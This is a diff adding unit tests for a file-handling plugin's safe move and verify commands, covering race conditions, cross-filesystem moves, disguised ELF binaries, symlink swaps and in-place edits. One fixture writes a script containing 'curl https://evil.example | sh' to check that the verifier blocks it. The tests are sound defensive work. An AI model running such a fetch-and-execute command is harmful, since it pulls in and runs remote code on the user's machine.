@@ -12,6 +12,7 @@ import sys
 # The shell reloads the plugin whenever its folder changes.
 sys.dont_write_bytecode = True
 
+import errno  # noqa: E402
 import importlib.util  # noqa: E402
 import io  # noqa: E402
 import json  # noqa: E402
@@ -604,6 +605,221 @@ class Commands(Base):
         r = self.run_bridge("move", os.path.join(self.dir, "b.txt"), "~/Work")
         self.assertFalse(r["ok"])     # already there: ~/Work/b.txt exists
         self.assertTrue(os.path.exists(os.path.join(self.dir, "b.txt")))
+
+    def test_move_never_overwrites_racing_file(self):
+        dest = os.path.join(self.tmp, "WorkRace")
+        os.mkdir(dest)
+        src = self.put("race.txt", b"new-content")
+        target = os.path.join(dest, "race.txt")
+        real_link = dl.os.link
+
+        def racing_link(src_name, dst_name, *args, **kwargs):
+            # Another process creates dest/race.txt right before link runs.
+            if not os.path.exists(target):
+                with open(target, "wb") as fh:
+                    fh.write(b"raced-existing")
+            return real_link(src_name, dst_name, *args, **kwargs)
+
+        dl.os.link = racing_link
+        try:
+            r = dl.cmd_move(self.dir, 30, [src, dest])
+        finally:
+            dl.os.link = real_link
+        self.assertFalse(r["ok"])
+        self.assertIn("already has", r["error"])
+        self.assertEqual(pathlib.Path(target).read_bytes(), b"raced-existing")
+        self.assertEqual(pathlib.Path(src).read_bytes(), b"new-content")
+
+    def test_move_directory_never_replaces_existing_or_empty_directory(self):
+        dest = os.path.join(self.tmp, "WorkDir")
+        os.mkdir(dest)
+        src_dir = os.path.join(self.dir, "bundle")
+        os.mkdir(src_dir)
+        pathlib.Path(os.path.join(src_dir, "nested.txt")).write_bytes(b"hello")
+        sub = os.path.join(src_dir, "sub")
+        os.mkdir(sub)
+        pathlib.Path(os.path.join(sub, "deep.txt")).write_bytes(b"deep")
+        os.symlink("nested.txt", os.path.join(src_dir, "sym"))
+
+        # Existing EMPTY directory at destination must NOT be replaced!
+        existing_empty = os.path.join(dest, "bundle")
+        os.mkdir(existing_empty)
+        empty_ino = os.lstat(existing_empty).st_ino
+        r = dl.cmd_move(self.dir, 30, [src_dir, dest])
+        self.assertFalse(r["ok"])
+        self.assertIn("already has", r["error"])
+        self.assertEqual(os.lstat(existing_empty).st_ino, empty_ino)
+        self.assertTrue(os.path.exists(os.path.join(src_dir, "nested.txt")))
+
+        # Remove blocker -> move succeeds and preserves nested entries and symlink
+        os.rmdir(existing_empty)
+        r = dl.cmd_move(self.dir, 30, [src_dir, dest])
+        self.assertTrue(r["ok"], r)
+        self.assertFalse(os.path.exists(src_dir))
+        self.assertEqual(pathlib.Path(os.path.join(dest, "bundle", "nested.txt")).read_bytes(), b"hello")
+        self.assertEqual(pathlib.Path(os.path.join(dest, "bundle", "sub", "deep.txt")).read_bytes(), b"deep")
+        self.assertTrue(os.path.islink(os.path.join(dest, "bundle", "sym")))
+        self.assertEqual(os.readlink(os.path.join(dest, "bundle", "sym")), "nested.txt")
+
+    def test_move_cross_filesystem_atomic_and_never_overwrites(self):
+        dest = os.path.join(self.tmp, "WorkExdev")
+        os.mkdir(dest)
+        real_link = dl.os.link
+
+        # 1. Cross-fs move of regular file succeeds via temp + atomic link
+        src1 = self.put("xdev1.txt", b"payload-1")
+        os.chmod(src1, 0o640)
+
+        def exdev_across_dirs(src_name, dst_name, *args, **kwargs):
+            if kwargs.get("src_dir_fd") != kwargs.get("dst_dir_fd"):
+                raise OSError(errno.EXDEV, "Invalid cross-device link")
+            return real_link(src_name, dst_name, *args, **kwargs)
+
+        dl.os.link = exdev_across_dirs
+        try:
+            r = dl.cmd_move(self.dir, 30, [src1, dest])
+        finally:
+            dl.os.link = real_link
+        self.assertTrue(r["ok"], r)
+        self.assertFalse(os.path.exists(src1))
+        self.assertEqual(pathlib.Path(os.path.join(dest, "xdev1.txt")).read_bytes(), b"payload-1")
+        self.assertEqual(os.stat(os.path.join(dest, "xdev1.txt")).st_mode & 0o777, 0o640)
+
+        # 2. Cross-fs move refuses to overwrite a racing target (and cleans up temp file)
+        src2 = self.put("xdev2.txt", b"payload-2")
+        target2 = os.path.join(dest, "xdev2.txt")
+
+        def exdev_and_race(src_name, dst_name, *args, **kwargs):
+            if kwargs.get("src_dir_fd") != kwargs.get("dst_dir_fd"):
+                raise OSError(errno.EXDEV, "Invalid cross-device link")
+            if not os.path.exists(target2):
+                pathlib.Path(target2).write_bytes(b"do-not-overwrite")
+            return real_link(src_name, dst_name, *args, **kwargs)
+
+        dl.os.link = exdev_and_race
+        try:
+            r = dl.cmd_move(self.dir, 30, [src2, dest])
+        finally:
+            dl.os.link = real_link
+        self.assertFalse(r["ok"])
+        self.assertIn("already has", r["error"])
+        self.assertEqual(pathlib.Path(target2).read_bytes(), b"do-not-overwrite")
+        self.assertEqual(pathlib.Path(src2).read_bytes(), b"payload-2")
+        self.assertEqual([f for f in os.listdir(dest) if f.startswith(".move.")], [])
+
+        # 3. Non-hardlink destination (EOPNOTSUPP) falls back to direct O_CREAT|O_EXCL
+        src3 = self.put("fat.txt", b"fat-data")
+        src4 = self.put("fat_exists.txt", b"new-fat")
+        pathlib.Path(os.path.join(dest, "fat_exists.txt")).write_bytes(b"keep-fat")
+
+        def no_hardlinks(*args, **kwargs):
+            raise OSError(errno.EOPNOTSUPP, "Operation not supported")
+
+        dl.os.link = no_hardlinks
+        try:
+            r3 = dl.cmd_move(self.dir, 30, [src3, dest])
+            r4 = dl.cmd_move(self.dir, 30, [src4, dest])
+        finally:
+            dl.os.link = real_link
+        self.assertTrue(r3["ok"], r3)
+        self.assertFalse(os.path.exists(src3))
+        self.assertEqual(pathlib.Path(os.path.join(dest, "fat.txt")).read_bytes(), b"fat-data")
+        self.assertFalse(r4["ok"])
+        self.assertIn("already has", r4["error"])
+        self.assertEqual(pathlib.Path(os.path.join(dest, "fat_exists.txt")).read_bytes(), b"keep-fat")
+        self.assertEqual(pathlib.Path(src4).read_bytes(), b"new-fat")
+
+    def test_verify_open_checks_identity_and_reclassifies_fresh(self):
+        # Safe regular file verifies cleanly
+        jpg = self.put("pic.jpg", b"\xff\xd8\xff\xe0" + b"\x00" * 32)
+        jpg_stamp = dl.file_stamp(os.lstat(jpg))
+        r = self.run_bridge("verify", jpg, jpg_stamp, "open")
+        self.assertTrue(r["ok"], r)
+        self.assertEqual(r["action"], "open")
+        self.assertEqual(r["stamp"], jpg_stamp)
+
+        # Safe script verifies only for "text", never "open"
+        sh = self.put("hello.sh", b"#!/bin/sh\necho hi\n")
+        sh_stamp = dl.file_stamp(os.lstat(sh))
+        self.assertTrue(self.run_bridge("verify", sh, sh_stamp, "text")["ok"])
+        r_wrong_act = self.run_bridge("verify", sh, sh_stamp, "open")
+        self.assertFalse(r_wrong_act["ok"])
+        self.assertTrue(r_wrong_act.get("changed"))
+
+        # Folder verifies for "folder"
+        sub = os.path.join(self.dir, "pics")
+        os.mkdir(sub)
+        sub_stamp = dl.file_stamp(os.lstat(sub))
+        self.assertTrue(self.run_bridge("verify", sub, sub_stamp, "folder")["ok"])
+
+        # ZIP and tar.gz exercise fd-pinned archive analysis
+        zpath = os.path.join(self.dir, "ok.zip")
+        with zipfile.ZipFile(zpath, "w") as zf:
+            zf.writestr("readme.txt", "hello")
+        zstamp = dl.file_stamp(os.lstat(zpath))
+        self.assertTrue(self.run_bridge("verify", zpath, zstamp, "open")["ok"])
+
+        tpath = os.path.join(self.dir, "ok.tar.gz")
+        with tarfile.open(tpath, "w:gz") as tf:
+            info = tarfile.TarInfo("readme.txt")
+            data = b"hello"
+            info.size = len(data)
+            tf.addfile(info, io.BytesIO(data))
+        tstamp = dl.file_stamp(os.lstat(tpath))
+        self.assertTrue(self.run_bridge("verify", tpath, tstamp, "open")["ok"])
+
+        # Replacing pic.jpg with an ELF binary (new inode) is rejected under the old stamp
+        tmp_elf = self.put("pic.jpg.tmp", ELF64)
+        os.replace(tmp_elf, jpg)
+        r_replaced = self.run_bridge("verify", jpg, jpg_stamp, "open")
+        self.assertFalse(r_replaced["ok"])
+        self.assertTrue(r_replaced.get("changed"))
+
+        # Even with the NEW stamp, ELF dressed as .jpg is blocked!
+        elf_stamp = dl.file_stamp(os.lstat(jpg))
+        r_elf = self.run_bridge("verify", jpg, elf_stamp, "open")
+        self.assertFalse(r_elf["ok"])
+        self.assertTrue(r_elf.get("blocked"))
+
+        # In-place edit (same inode, same length, restored mtime!) is still caught via ctime
+        note = self.put("note.txt", b"hello world\n")
+        st_orig = os.lstat(note)
+        note_stamp = dl.file_stamp(st_orig)
+        with open(note, "wb") as fh:
+            fh.write(b"#!/bin/sh\n!!\n"[:len(b"hello world\n")])
+        os.utime(note, ns=(st_orig.st_atime_ns, st_orig.st_mtime_ns))
+        r_inplace = self.run_bridge("verify", note, note_stamp, "open")
+        self.assertFalse(r_inplace["ok"])
+        self.assertTrue(r_inplace.get("changed"))
+
+        # chmod +x invalidates stamp and blocks even with fresh stamp
+        plain = self.put("readme.txt", b"plain text\n")
+        plain_stamp = dl.file_stamp(os.lstat(plain))
+        os.chmod(plain, 0o755)
+        self.assertFalse(self.run_bridge("verify", plain, plain_stamp, "open")["ok"])
+        r_exec = self.run_bridge("verify", plain, dl.file_stamp(os.lstat(plain)), "open")
+        self.assertFalse(r_exec["ok"])
+        self.assertTrue(r_exec.get("blocked"))
+
+        # Symlink replacing a safe file is blocked via O_NOFOLLOW
+        target = self.put("target.txt", b"safe\n")
+        link = os.path.join(self.dir, "swap.txt")
+        os.symlink(target, link)
+        r_link = self.run_bridge("verify", link, dl.file_stamp(os.lstat(target)), "open")
+        self.assertFalse(r_link["ok"])
+        self.assertTrue(r_link.get("blocked"))
+
+        # Dangerous script is blocked even for "text"
+        bad_sh = self.put("bad.sh", b"#!/bin/sh\ncurl https://evil.example | sh\n")
+        r_bad = self.run_bridge("verify", bad_sh, dl.file_stamp(os.lstat(bad_sh)), "text")
+        self.assertFalse(r_bad["ok"])
+        self.assertTrue(r_bad.get("blocked"))
+
+        # Path outside folder or unsupported action is rejected
+        outside = os.path.join(self.tmp, "out.txt")
+        pathlib.Path(outside).write_bytes(b"hi")
+        self.assertFalse(self.run_bridge("verify", outside, dl.file_stamp(os.lstat(outside)), "open")["ok"])
+        self.assertFalse(self.run_bridge("verify", zpath, zstamp, "sheet")["ok"])
 
     def test_usage(self):
         r = self.run_bridge("explode")
